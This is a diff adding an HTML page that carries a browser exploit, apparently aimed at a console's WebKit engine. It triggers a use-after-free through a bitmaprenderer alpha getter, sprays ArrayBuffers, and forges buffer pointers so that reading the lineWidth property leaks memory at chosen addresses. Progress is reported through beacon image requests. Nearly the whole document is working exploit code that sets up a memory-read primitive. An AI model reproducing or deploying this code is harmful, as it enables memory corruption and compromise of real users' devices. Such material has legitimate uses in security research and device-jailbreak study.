@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4S = exact devravik V650 port — forged stateStack oracle</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4S: exact V650 port — bmr+alpha getter UAF, AB(768)x200, forge m_buffer, lineWidth reads target</pre>
+<script>
+'use strict';
+/*
+  F4S = EXACT devravik V650 port to our beacon stack. 14.20 Pro CFI-7000.
+
+  V650 recipe (retail-proven):
+    - canvas 1x1, getContext('bitmaprenderer', {alpha getter}).
+      getter reentrantly: innerCtx = canvas.getContext('2d'); return true.
+      outer bmr call frees the 2d context; innerCtx wrapper survives = UAF.
+    - flush dealloc: 600 x ArrayBuffer(16).
+    - AB(768) spray x200.
+    - forge ALL ABs: m_buffer+112 = target (u32 lo/hi), m_capacity+120 u32=1,
+      m_size+124 u32=1. NO vtable/m_canvas forge.
+    - read innerCtx.lineWidth -> engine derefs m_buffer, reads 8B at target+48.
+    - null innerCtx + clear forge immediately after.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4S-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+var TARGETS = [
+  [0x00007FFF, 0xFFFC0000, 'freebsd-stack-8k'],
+  [0x00007FFF, 0xFFF00000, 'stack-32k'],
+  [0x00007FFF, 0xFF000000, 'stack-64k'],
+  [0x00000003, 0x10000000, 'heap-13G'],
+  [0x00000000, 0x60388000, 'eboot-1.5G'],
+  [0x00000000, 0xCA700000, 'libc-3.4G'],
+];
+var attempt = parseInt(localStorage.getItem('f4s_attempt') || '0', 10);
+var MAX = TARGETS.length;
+if (attempt >= MAX) { bk('EXHAUSTED', MAX + ' targets'); localStorage.setItem('f4s_attempt','0'); attempt = 0; }
+
+var tgt = TARGETS[attempt];
+var tgtHi = tgt[0], tgtLo = tgt[1];
+var tgtHex = '0x' + ('00000000'+tgtHi.toString(16)).slice(-8) + ('00000000'+tgtLo.toString(16)).slice(-8);
+bk('TGT', 'n=' + attempt + ' addr=' + tgtHex + ' ' + tgt[2]);
+try { localStorage.setItem('f4s_attempt', String(attempt + 1)); } catch(e) {}
+
+/* === UAF TRIGGER (V650 exact): bmr outer + alpha getter === */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var getterRan = false;
+var uafOpts = {};
+Object.defineProperty(uafOpts, 'alpha', { get: function() {
+  getterRan = true;
+  innerCtx = canvas.getContext('2d');
+  return true;
+}});
+var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+bk('UAF', 'bmr=' + (bmrCtx ? 'OK' : 'NULL') + ' getter=' + getterRan + ' inner=' + (innerCtx ? 'OK' : 'NULL'));
+
+if (!innerCtx) {
+  bk('FAIL', 'no-inner');
+} else {
+  for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+  var SPRAY_N = 200;
+  var abs = [], dvs = [];
+  for (var s = 0; s < SPRAY_N; s++) { var ab = new ArrayBuffer(768); abs.push(ab); dvs.push(new DataView(ab)); }
+  bk('SPRAY', 'n=' + SPRAY_N);
+
+  for (var w = 0; w < dvs.length; w++) {
+    var dv = dvs[w];
+    dv.setUint32(112, tgtLo, true);
+    dv.setUint32(116, tgtHi, true);
+    dv.setUint32(120, 1, true);
+    dv.setUint32(124, 1, true);
+  }
+
+  var leaked = innerCtx.lineWidth;
+
+  innerCtx = null;
+  for (var c = 0; c < dvs.length; c++) { dvs[c].setFloat64(112, 0, true); dvs[c].setUint32(120, 0, true); dvs[c].setUint32(124, 0, true); }
+
+  _fd[0] = leaked;
+  bk('HIT', 'addr=' + tgtHex + ' lw=' + leaked + ' hex=' + f2h(leaked) + ' big=0x' + _bu[1].toString(16) + _bu[0].toString(16));
+  try { localStorage.setItem('f4s_result', 'addr=' + tgtHex + '|lw=' + f2h(leaked)); localStorage.setItem('f4s_attempt', '-1'); } catch(e) {}
+  bk('DONE', 'attempt=' + attempt + ' leaked=' + f2h(leaked));
+}
+</script>
+</body>
+</html>
